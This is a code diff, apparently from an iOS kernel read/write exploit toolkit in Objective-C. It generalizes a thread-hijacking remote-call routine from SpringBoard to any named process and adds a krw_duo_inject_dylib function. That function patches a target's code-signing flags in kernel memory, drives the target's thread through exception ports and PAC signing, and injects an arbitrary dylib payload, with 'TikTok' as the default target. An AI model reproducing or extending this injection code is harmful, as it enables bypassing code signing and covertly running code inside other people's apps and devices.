+                0, 0, 0, &ignored, logger, NULL,
+                @"cleanup-close-socket");
+            sockFd = -1;
+        }
+    } else {
+        fileFd = -1;
+        sockFd = -1;
+    }
+    if (csflagsPatched) {
+        NSError *restoreError = nil;
+        BOOL restored = RCWrite64(ro + 0x20, originalQword,
+                                  &restoreError,
+                                  @"inject csflags restore");
+        if (restored &&
+            RCQuiesceTransport(180000, logger, &restoreError,
+                               @"inject-csflags-restore")) {
+            csflagsPatched = NO;
+            RCLog(logger,
+                  @"RC DUO INJECT csflags_restored address=0x%016llx value=0x%016llx target_pid=%d",
+                  ro + 0x20, originalQword, targetPID);
+        } else {
+            RCLog(logger,
+                  @"RC DUO INJECT csflags_restore_failed=1 address=0x%016llx original=0x%016llx target_pid=%d reboot_required=1",
+                  ro + 0x20, originalQword, targetPID);
+            if (!operationError) operationError = restoreError ?:
+                RCError(224, @"target csflags restore failed");
+            success = NO;
+        }
+    }
+    if (serverStarted) RCDuoPayloadServerStop(&server);
+    if (serverStarted && server.messageLength > 0) {
+        NSString *message = [[NSString alloc] initWithBytes:server.message
+            length:server.messageLength encoding:NSUTF8StringEncoding];
+        RCLog(logger, @"RC DUO INJECT target_message=%@",
+              message ?: @"<non-utf8>");
+    }
+    if (!success) {
+        NSError *reportedError = operationError ?:
+            RCError(225, @"dylib injection failed");
+        if (error) *error = reportedError;
+        RCLog(logger, @"RC DUO INJECT FAIL target_pid=%d error=%@",
+              targetPID, reportedError.localizedDescription ?: @"unknown");
+    }
+    return success;
+}
+
+typedef BOOL (^RCDuoRemoteBody)(
+    RCDuoPACSigner *signer, uint64_t targetThread,
+    uint64_t targetOriginalOptions, mach_port_t exceptionPort,
+    RCDuoExceptionMessage *pending, BOOL *pendingActive,
+    uint64_t targetProc, pid_t targetPID, krw_log_block_t logger,
+    NSError **error);
+
 static BOOL RCRunDuoRemoteCall(BOOL runOverlay,
+                               const char *targetName,
+                               pid_t targetPIDOverride,
+                               RCDuoRemoteBody remoteBody,
                                void (^progress)(NSInteger),
                                pid_t *remotePID, krw_log_block_t logger,
                                NSError **error) {
@@ -9732,20 +10444,26 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay,
     gRCProcFindLogger = logger;
     RCLog(logger, @"RC DUO BEGIN slide=0x%016llx", info.kernelSlide);
     if (runOverlay && progress) progress(0);
-    pid_t springBoardPID = RCTargetPIDFromArguments();
+    char targetNameBuffer[33] = {0};
+    RCTargetNameFromArguments(targetName, targetNameBuffer,
+                              sizeof(targetNameBuffer));
+    pid_t targetPID = targetPIDOverride > 1 ?
+        targetPIDOverride : RCTargetPIDFromArguments();
     if (!RCReadSessionBegin(&operationError,
                             @"remote-call discovery")) goto cleanup;
     readSessionOpen = YES;
     if (!RCResolveProcByPID(getpid(), info.kernelSlide, &selfProc,
                             &operationError)) goto cleanup;
-    if (springBoardPID > 1) {
-        if (!RCResolveProcByPID(springBoardPID, info.kernelSlide,
+    if (targetPID > 1) {
+        if (!RCResolveProcByPID(targetPID, info.kernelSlide,
                                 &targetProc, &operationError)) goto cleanup;
-    } else if (!RCResolveProcByName("SpringBoard", info.kernelSlide,
-                                    &targetProc, &springBoardPID,
+    } else if (!RCResolveProcByName(targetNameBuffer, info.kernelSlide,
+                                    &targetProc, &targetPID,
                                     &operationError)) {
         goto cleanup;
     }
+    RCLog(logger, @"RC DUO RESOLVED target_name=%s target_pid=%d",
+          targetNameBuffer, targetPID);
     selfTask = selfProc + o->proc_task;
     targetTask = targetProc + o->proc_task;
     if (!RCRead32(selfTask + o->task_shared_region_slide,
@@ -9881,9 +10599,9 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay,
         goto cleanup;
     }
     RCLog(logger,
-        @"RC DUO TARGET pid=%d proc=0x%016llx task=0x%016llx thread=0x%016llx tro=0x%016llx ctid=0x%x list=head-oldest",
-        springBoardPID, targetProc, targetTask, targetThread, targetTro,
-        targetCtid);
+        @"RC DUO TARGET name=%s pid=%d proc=0x%016llx task=0x%016llx thread=0x%016llx tro=0x%016llx ctid=0x%x list=head-oldest",
+        targetNameBuffer, targetPID, targetProc, targetTask, targetThread,
+        targetTro, targetCtid);
 
     exceptionPort = RCCreateExceptionPort(&operationError);
     if (!MACH_PORT_VALID(exceptionPort)) goto cleanup;
@@ -10170,17 +10888,29 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay,
         returnException.state.pc, returnException.state.x[0], validReturnTrap);
 
     BOOL pendingActive = YES;
-    BOOL overlayPassed = !runOverlay;
+    BOOL operationPassed = YES;
     RCDuoThreadState phaseOriginalState = firstException.state;
-    if (runOverlay && validReturnTrap && observedPID == springBoardPID) {
-        overlayPassed = RCDuoRunOverlay(
-            &pacSigner, targetThread, targetOriginalOptions, exceptionPort,
-            &returnException, &pendingActive, progress, logger,
-            &operationError);
-    } else if (runOverlay && !operationError) {
+    if ((runOverlay || remoteBody) && validReturnTrap &&
+        observedPID == targetPID) {
+        if (remoteBody) {
+            operationPassed = remoteBody(
+                &pacSigner, targetThread, targetOriginalOptions,
+                exceptionPort, &returnException, &pendingActive,
+                targetProc, targetPID, logger, &operationError);
+            if (!operationPassed && !operationError) {
+                operationError = RCError(171,
+                    @"remote session body did not complete");
+            }
+        } else {
+            operationPassed = RCDuoRunOverlay(
+                &pacSigner, targetThread, targetOriginalOptions,
+                exceptionPort, &returnException, &pendingActive, progress,
+                logger, &operationError);
+        }
+    } else if ((runOverlay || remoteBody) && !operationError) {
         operationError = RCError(46, [NSString stringWithFormat:
             @"remote getpid preflight returned %d, expected %d",
-            observedPID, springBoardPID]);
+            observedPID, targetPID]);
     }
     returnExceptionReplied = !pendingActive;
     if (pendingActive) {
@@ -10258,23 +10988,27 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay,
         goto cleanup;
     }
     RCLog(logger, @"RC DUO RESULT function=getpid value=%d expected=%d",
-          observedPID, springBoardPID);
+          observedPID, targetPID);
 
-    if (observedPID != springBoardPID) {
+    if (observedPID != targetPID) {
         operationError = RCError(46, [NSString stringWithFormat:
             @"remote getpid returned %d, expected %d", observedPID,
-            springBoardPID]);
+            targetPID]);
         goto cleanup;
     }
-    if (runOverlay && !overlayPassed) {
+    if ((runOverlay || remoteBody) && !operationPassed) {
         if (!operationError)
-            operationError = RCError(167, @"Duo RemoteCall overlay failed");
+            operationError = runOverlay ?
+                RCError(167, @"Duo RemoteCall overlay failed") :
+                RCError(171, @"remote session body failed");
         goto cleanup;
     }
     if (remotePID) *remotePID = observedPID;
     RCLog(logger,
-        @"RC DUO PASS function=%@ pid=%d thread=0x%016llx restore=state,fields,task-guard handler=retained replaceable_same_boot=1",
-        runOverlay ? @"remote-call" : @"getpid", observedPID, targetThread);
+        @"RC DUO PASS function=%@ name=%s pid=%d thread=0x%016llx restore=state,fields,task-guard handler=retained replaceable_same_boot=1",
+        remoteBody ? @"inject-body" :
+            (runOverlay ? @"remote-call" : @"getpid"),
+        targetNameBuffer, observedPID, targetThread);
     success = YES;
 
 cleanup:
@@ -10633,10 +11367,34 @@ cleanup:
 
 BOOL krw_duo_remotecall_getpid(pid_t *remotePID, krw_log_block_t logger,
                                NSError **error) {
-    return RCRunDuoRemoteCall(NO, nil, remotePID, logger, error);
+    return RCRunDuoRemoteCall(NO, NULL, -1, nil, nil, remotePID,
+                              logger, error);
 }
 
 BOOL krw_duo_remote_call(void (^progress)(NSInteger),
                          krw_log_block_t logger, NSError **error) {
-    return RCRunDuoRemoteCall(YES, progress, NULL, logger, error);
+    return RCRunDuoRemoteCall(YES, NULL, -1, nil, progress, NULL,
+                              logger, error);
+}
+
+BOOL krw_duo_inject_dylib(const char *targetName, NSData *payload,
+                          krw_log_block_t logger, NSError **error) {
+    if (!payload || payload.length == 0) {
+        if (error) *error = RCError(226, @"injection payload is empty");
+        return NO;
+    }
+    const char *name = (targetName && *targetName) ? targetName : "TikTok";
+    NSData *heldPayload = payload;
+    RCDuoRemoteBody body = ^BOOL(
+        RCDuoPACSigner *signer, uint64_t targetThread,
+        uint64_t targetOriginalOptions, mach_port_t exceptionPort,
+        RCDuoExceptionMessage *pending, BOOL *pendingActive,
+        uint64_t targetProc, pid_t targetPID, krw_log_block_t bodyLogger,
+        NSError **bodyError) {
+        return RCDuoInjectDylibBody(
+            signer, targetThread, targetOriginalOptions, exceptionPort,
+            pending, pendingActive, targetProc, targetPID,
+            heldPayload.bytes, heldPayload.length, bodyLogger, bodyError);
+    };
+    return RCRunDuoRemoteCall(NO, name, -1, body, nil, NULL, logger, error);
 }
